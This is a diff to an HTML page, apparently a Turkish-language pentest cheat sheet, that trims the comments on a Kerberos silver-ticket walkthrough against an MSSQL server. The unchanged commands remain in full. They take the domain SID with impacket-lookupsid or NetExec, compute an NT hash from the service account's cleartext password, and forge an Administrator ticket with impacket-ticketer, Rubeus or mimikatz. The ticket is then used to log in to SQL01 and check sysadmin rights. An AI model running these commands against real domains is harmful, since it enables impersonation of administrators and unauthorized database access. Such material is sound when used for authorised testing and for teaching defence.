@@ -376,7 +376,7 @@
         <div class="tab-panel" role="tabpanel" id="panel-linux" aria-labelledby="tab-linux">
           <div class="cmd">
             <h3><span class="n">1</span>Domain SID'i al</h3>
-            <div class="code" data-lang="bash"><pre><code><span class="cm"># son parametre en yüksek RID; 0 verilince yalnızca domain SID'i yazar</span>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># domain SID'i yazar</span>
 impacket-lookupsid corp.local/svc_sql:'Summer2024!'@10.0.0.10 0
 
 <span class="cm"># NetExec</span>
@@ -385,22 +385,19 @@ nxc ldap 10.0.0.10 -u svc_sql -p 'Summer2024!' --get-sid</code></pre></div>
 
           <div class="cmd">
             <h3><span class="n">2</span>Parolanın NT hash'ini hesapla</h3>
-            <div class="code" data-lang="bash"><pre><code><span class="cm"># ticketer parolayı değil NT hash'i ister; NT hash, parolanın UTF-16LE MD4 özetidir</span>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># NT hash'i yazar</span>
 python3 -c 'import hashlib; print(hashlib.new("md4", "Summer2024!".encode("utf-16le")).hexdigest())'</code></pre></div>
           </div>
 
           <div class="cmd">
             <h3><span class="n">3</span>Ticket'ı üret</h3>
-            <div class="code" data-lang="bash"><pre><code><span class="cm"># KDC'ye sormadan, svc_sql'in hash'iyle Administrator adına MSSQLSvc ticket'ı üretir</span>
-<span class="cm"># -nthash: servisi çalıştıran hesabın (svc_sql) NT hash'i</span>
-<span class="cm"># -spn: ticket'ın geçerli olacağı servis, son parametre: ticket'taki kullanıcı</span>
-<span class="cm"># çıktı: Administrator.ccache</span>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># Administrator adına MSSQLSvc ticket'ı üretir</span>
 impacket-ticketer -nthash 72f0eefcc213ea8f350773b831cf2c9c -domain-sid S-1-5-21-1004336348-1177238915-682003330 -domain corp.local -spn MSSQLSvc/sql01.corp.local:1433 Administrator</code></pre></div>
           </div>
 
           <div class="cmd">
             <h3><span class="n">4</span>Ticket'ı kullan</h3>
-            <div class="code" data-lang="bash"><pre><code><span class="cm"># Kerberos araçları ticket'ı bu dosyadan okur; -k: Kerberos kullan, -no-pass: parola sorma</span>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># ticket'la SQL01'e bağlanır</span>
 export KRB5CCNAME=Administrator.ccache
 impacket-mssqlclient -k -no-pass sql01.corp.local</code></pre></div>
           </div>
@@ -414,9 +411,9 @@ impacket-mssqlclient -k -no-pass sql01.corp.local</code></pre></div>
 
           <div class="cmd">
             <h3><span class="n">2</span>Ticket'ı üret ve yükle</h3>
-            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: parolanın NT hash'ini (rc4_hmac) ve AES key'lerini hesaplar</span>
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: NT hash'i yazar</span>
 Rubeus.exe hash /password:Summer2024!
-<span class="cm">:: svc_sql'in hash'iyle Administrator adına MSSQLSvc ticket'ı üretir, /ptt ile oturuma yükler</span>
+<span class="cm">:: ticket'ı üretir ve oturuma yükler</span>
 Rubeus.exe silver /service:MSSQLSvc/sql01.corp.local:1433 /rc4:72f0eefcc213ea8f350773b831cf2c9c /user:Administrator /domain:corp.local /sid:S-1-5-21-1004336348-1177238915-682003330 /ptt
 
 <span class="cm">:: mimikatz</span>
@@ -425,7 +422,7 @@ mimikatz.exe "kerberos::golden /domain:corp.local /sid:S-1-5-21-1004336348-11772
 
           <div class="cmd">
             <h3><span class="n">3</span>Ticket'ı kullan</h3>
-            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: -E: oturumdaki Kerberos ticket'ıyla bağlanır</span>
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: ticket'la SQL01'e bağlanır</span>
 sqlcmd -S sql01.corp.local -E -Q "SELECT SYSTEM_USER, IS_SRVROLEMEMBER('sysadmin')"</code></pre></div>
           </div>
         </div>
